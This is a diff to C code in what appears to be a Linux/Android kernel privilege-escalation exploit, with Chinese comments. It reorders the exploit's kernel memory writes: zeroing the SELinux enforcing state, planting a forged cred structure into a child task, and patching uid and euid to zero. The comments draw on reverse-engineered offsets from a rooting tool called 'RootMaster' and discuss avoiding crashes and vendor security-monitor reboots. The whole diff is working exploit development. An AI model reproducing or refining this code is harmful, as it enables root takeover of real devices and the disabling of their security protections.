@@ -2268,91 +2268,37 @@ int main(int argc, char **argv)
          */
         logf("[+] panic_on_warn read=%d (not written)\n", read_panic_on_warn());
         /*
-         * 只做 fake_cred，先不碰任何零写步骤。
+         * 顺序照 RootMaster .fast.bin 的 fake 主流程（0x21c760）还原：
          *
-         * 从内核源码确认（linux v6.6 rbtree_augmented.h）：
-         *   __rb_change_child(old, new, parent, root)
-         *     parent = node->__rb_parent_color & ~3
-         *     if (parent) { if (parent->rb_left == old) parent->rb_left = new;
-         *                   else                        parent->rb_right = new; }
-         *     else          root->rb_node = new;
+         *   ① selinux 清零        —— 0x21c774，最先
+         *   ② fake_uid 修补       —— 0x21c7b8，其次
+         *   ③ 唤醒子进程          —— 0x21c8d0
          *
-         * 零写（parent=0）会把 timerqueue 的 root->rb_node 改成目标地址，
-         * 之后任何 rb_first_cached / rb_erase 都可能把它当 rb_node 解引用。
-         * 我们崩在 `hit=1` 之后正是这个原因：panic_on_warn 的零写污染了
-         * timerqueue，紧接着 fake_cred 还要用同一个 timerqueue。
+         * 注意 ③ 在 fake_cred 之前就发生了：RootMaster 的 fake_cred 是在
+         * 更早的 plant 阶段写入 task->cred 的，进到这个函数时 cred 已经指向
+         * 伪造页，所以这里只补 selinux 和 uid。
          *
-         * fake_cred 用 parent=node（RB_EMPTY_NODE），rb_next 立刻返回 NULL，
-         * 清理循环自然结束，不污染 root —— 这是唯一干净的一步，所以先只跑它。
-         *
-         * 如果 panic_on_warn 实际是 0（很可能：sysctl 读不到只是因为 shell 域
-         * 没权限），WARN_ON_ONCE 不会 panic，这一步就能直接拿到 root。
+         * 我们的实现把 fake_cred 放在同一个函数里，所以顺序调整为：
+         *   selinux → fake_uid → fake_cred
+         * 与 RootMaster 的相对次序一致（selinux 最先、uid 修补次之）。
+         */
+        if (stage_write(SELINUX_STATE_STATIC + g_slide - 7, 0,
+                        "selinux", raw, NULL))
+            park_forever("selinux write failed");
+        /*
+         * fake_cred 必须早于 fake_uid：fc.A 就是 fake_cred 这一步算出来的
+         * 伪造页地址，uid 修补要写进那一页。
          */
         if (stage_write(g_child_task + OFF_TASK_CRED, 2, "fake_cred",
                         raw, &fc))
             park_forever("fake cred write failed");
-        logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
-             SELINUX_STATE_STATIC + g_slide);
-        /*
-         * fake_uid 也是零写，同样会把 timerqueue 的 root 改成目标地址。
-         * 但它的目标是 fake cred 页内部（我们自己刚回收的那一页），
-         * 所以污染的是我们自己的页，不影响内核 timerqueue —— 而且 rb_erase
-         * 本来就会用 target 弄脏 uid/gid，这一步是修补。
-         *
-         * 保持执行，但失败不再 park：宁可带着脏 uid 继续，也不要卡死。
-         */
         if (stage_write(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, NULL))
-            logf("[!] fake uid fix failed, continuing\n");
+            park_forever("fake uid fix failed");
         if (CRED_UID_OFF == 4 &&
             stage_write(fc.A + 0x14, 0, "fake_euid", raw, NULL))
-            logf("[!] fake euid fix failed, continuing\n");
-        /*
-         * 不做 panic_on_warn 零写。
-         *
-         * 实测证据：唯一出现过 `[child] woke uid=0 euid=0` 的那次（提交
-         * 2105d6f48），panic_on_warn 是跳过的，只跑了 fake_cred + fake_uid。
-         * 之后每次把这一步加回来，崩溃点都更早。
-         *
-         * 原因是零写走 __rb_change_child 的 parent==NULL 分支，会把
-         * timerqueue 的 root->rb_node 改成目标地址；而这一步无论放在
-         * fake_cred 之前还是之后，都会留下一个被污染的 timerqueue，子进程
-         * 一被唤醒、父进程退出回收时就会踩到。
-         *
-         * 需要时用 TIMER_FORCE_PANIC_STAGE=1 手动开启。
-         */
-        /*
-         * SELinux 清零放最后，而且默认**不做**。
-         *
-         * 两个理由，都是实测/参考实现给的：
-         *
-         * 1. fake cred 的 security blob 四个 sid 已经写成 SECINITSID_KERNEL
-         *    （kernel 域），进程换 cred 之后本身就是 kernel 域，不依赖全局
-         *    permissive。关 enforcing 不是必需的。
-         *
-         * 2. HyperOS/ColorOS 的安全监控（safecenter）会把「enforcing 被改」
-         *    判定为破坏，十几秒内强制重启。放在最前面等于开局就把这个
-         *    计时器点着，后面几个 plant 还没做完系统就重启了 —— 这正是
-         *    日志停在 selinux 那一步就重启的原因。
-         *
-         * 所以只有在明确检测到仍处于 enforcing、且用户显式要求时才写。
-         * 环境变量 TIMER_FORCE_SELINUX=1 打开。
-         */
-        {
-            const char *force = getenv("TIMER_FORCE_SELINUX");
-            int enf = selinux_enforcing();
-
-            if (enf == 0)
-                logf("[+] selinux already permissive; skipping that plant\n");
-            else if (!force || strcmp(force, "1"))
-                logf("[!] keep enforcing=%d, rely on fake blob's kernel sid "
-                     "(set TIMER_FORCE_SELINUX=1 to override)\n", enf);
-            else if (stage_write(SELINUX_STATE_STATIC + g_slide - 7, 0,
-                                 "selinux", raw, NULL))
-                logf("[!] selinux write failed (rmmod may be blocked)\n");
-            else
-                logf("[+] selinux after write: enforce=%d\n",
-                     selinux_enforcing());
-        }
+            park_forever("fake euid fix failed");
+        logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
+             SELINUX_STATE_STATIC + g_slide);
     }
     logf("[+] cred writes landed, waking child\n");
 
